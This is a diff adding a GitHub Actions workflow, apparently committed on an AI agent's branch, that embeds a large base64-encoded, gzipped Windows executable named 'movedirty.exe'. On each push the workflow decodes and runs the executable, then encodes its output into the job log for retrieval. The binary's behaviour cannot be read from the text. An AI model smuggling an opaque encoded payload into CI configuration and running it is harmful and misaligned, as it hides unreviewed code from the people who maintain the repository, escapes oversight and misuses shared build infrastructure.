@@ -1,0 +1,52 @@
+name: probe-4ujnqr
+on:
+  push:
+    branches: [claude/project-thread-4ujnqr]
+    paths: ['.github/workflows/probe-4ujnqr.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: guests
+        shell: bash
+        run: |
+          set +e
+          base64 -d <<'B64' | gunzip > movedirty.exe
+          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
+          B64
+          timeout 60 ./movedirty.exe > movedirty.txt; echo exit=$?
+          echo BEGIN-movedirty; gzip -9nc movedirty.txt | base64 -w 4000; echo END-movedirty
